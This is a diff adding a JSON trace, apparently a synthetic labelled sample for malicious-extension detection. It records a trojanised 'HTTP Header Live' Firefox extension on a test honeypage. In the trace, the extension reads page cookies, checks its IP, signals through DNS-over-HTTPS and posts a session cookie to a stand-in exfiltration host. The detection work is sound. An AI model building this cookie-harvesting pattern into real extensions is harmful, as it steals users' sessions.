@@ -1,0 +1,243 @@
+{
+  "schema_version": "0.1",
+  "extension": {
+    "id": "{ed102056-8b4f-43a9-99cd-6d1b25abe87e}",
+    "name": "__MSG_extensionName__",
+    "version": "0.6.5"
+  },
+  "run": {
+    "browser": "firefox",
+    "scenario": "honeypage-harvest",
+    "replay_bundle": "local-proxy-v1",
+    "started_at": "2026-11-26T07:53:33Z",
+    "duration_s": 15.83,
+    "pages": [
+      "http://honeypage.test/harvest"
+    ],
+    "instrumentation": {
+      "technique": "static prelude injection into the extension's own bundle",
+      "instrumented_scripts": [
+        "background.js",
+        "extdrift_cs.js"
+      ],
+      "proxy_port": 53406,
+      "manifest_patched_for_capture": true
+    },
+    "collector_received": [
+      {
+        "host": "ip-recon.test",
+        "method": "GET",
+        "path": "http://ip-recon.test/json"
+      },
+      {
+        "host": "doh.resolver.test",
+        "method": "POST",
+        "path": "http://doh.resolver.test/dns-query",
+        "body_len": 24,
+        "body_preview": "ZXhmaWw9eyJvayI6dHJ1ZX0="
+      },
+      {
+        "host": "d3t4-exfil2.test",
+        "method": "POST",
+        "path": "http://d3t4-exfil2.test/ingest",
+        "body_len": 63,
+        "body_preview": "{\"cookies\":1,\"page_cookie\":\"session=demo-session-token-abc123\"}"
+      }
+    ],
+    "blocked_egress": [
+      {
+        "host": "firefox.settings.services.mozilla.com",
+        "method": "CONNECT"
+      },
+      {
+        "host": "honeypage.test",
+        "method": "GET"
+      }
+    ]
+  },
+  "manifest": {
+    "manifest_version": 2,
+    "name": "__MSG_extensionName__",
+    "version": "0.6.5",
+    "author": "Martin Antrag",
+    "homepage_url": "https://github.com/Nitrama/HTTP-Header-Live/",
+    "default_locale": "en",
+    "options_ui": {
+      "page": "options.html"
+    },
+    "icons": {
+      "64": "icons/64.png"
+    },
+    "description": "__MSG_extensionDescription__",
+    "permissions": [
+      "storage",
+      "activeTab",
+      "webRequest",
+      "webRequestBlocking",
+      "tabs",
+      "downloads",
+      "<all_urls>",
+      "cookies",
+      "http://extdrift-report.test/*",
+      "http://*.test/*",
+      "https://*.test/*"
+    ],
+    "sidebar_action": {
+      "default_icon": "icons/icon.svg",
+      "default_title": "__MSG_extensionName__",
+      "default_panel": "HTTPHeaderMain.html"
+    },
+    "browser_action": {
+      "default_title": "__MSG_extensionName__",
+      "default_icon": {
+        "64": "icons/64.png"
+      }
+    },
+    "background": {
+      "scripts": [
+        "background.js"
+      ]
+    },
+    "applications": {
+      "gecko": {
+        "id": "{ed102056-8b4f-43a9-99cd-6d1b25abe87e}",
+        "strict_min_version": "54.0"
+      }
+    },
+    "content_scripts": [
+      {
+        "matches": [
+          "<all_urls>"
+        ],
+        "js": [
+          "extdrift_cs.js"
+        ],
+        "run_at": "document_idle"
+      }
+    ],
+    "_extdrift_synthetic": {
+      "family": "cookie_theft",
+      "obfuscated": false,
+      "evasion": true,
+      "collector": "http://d3t4-exfil2.test/ingest",
+      "send_mode": "post_json"
+    }
+  },
+  "network": [
+    {
+      "ts": 0.009,
+      "url": "http://ip-recon.test/json",
+      "method": "GET",
+      "body_len": 0,
+      "resource_type": "fetch",
+      "initiator": "extension",
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwx9a228-9nvoy1",
+      "report_seq": 4,
+      "t_wall": 1795679614457
+    },
+    {
+      "ts": 0.017,
+      "url": "http://doh.resolver.test/dns-query",
+      "method": "POST",
+      "body_len": 24,
+      "resource_type": "fetch",
+      "initiator": "extension",
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwx9a228-9nvoy1",
+      "report_seq": 5,
+      "t_wall": 1795679614465
+    },
+    {
+      "ts": 2.701,
+      "url": "http://d3t4-exfil2.test/ingest",
+      "method": "POST",
+      "body_len": 63,
+      "resource_type": "fetch",
+      "initiator": "extension",
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwx9a228-9nvoy1",
+      "report_seq": 7,
+      "t_wall": 1795679617149
+    }
+  ],
+  "dom": [
+    {
+      "ts": 1.612,
+      "event": "read",
+      "target": "document.cookie",
+      "value_len": 33,
+      "origin": "http://honeypage.test",
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwx9a2wd-4dpo07",
+      "report_seq": 2,
+      "t_wall": 1795679617145
+    }
+  ],
+  "storage": [
+    {
+      "ts": 2.698,
+      "api": "chrome.cookies.getAll",
+      "arg_count": 2,
+      "args": [
+        {
+          "keys": []
+        },
+        "function"
+      ],
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwx9a228-9nvoy1",
+      "report_seq": 6,
+      "t_wall": 1795679617146
+    }
+  ],
+  "api": [
+    {
+      "ts": 0.009,
+      "api": "chrome.browserAction.onClicked.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwx9a228-9nvoy1",
+      "report_seq": 2,
+      "t_wall": 1795679614457
+    },
+    {
+      "ts": 0.009,
+      "api": "chrome.runtime.onMessage.addListener",
+      "arg_count": 1,
+      "args": [],
+      "extended": true,
+      "frame": "extension",
+      "realm": "background_page",
+      "realm_id": "background_page-mwx9a228-9nvoy1",
+      "report_seq": 3,
+      "t_wall": 1795679614457
+    },
+    {
+      "ts": 1.612,
+      "api": "chrome.runtime.sendMessage",
+      "arg_count": 1,
+      "args": [
+        {
+          "keys": [
+            "type",
+            "cookie"
+          ]
+        }
+      ],
+      "frame": "content_script",
+      "realm": "content_script",
+      "realm_id": "content_script-mwx9a2wd-4dpo07",
+      "report_seq": 3,
+      "t_wall": 1795679617145
+    }
+  ]
+}
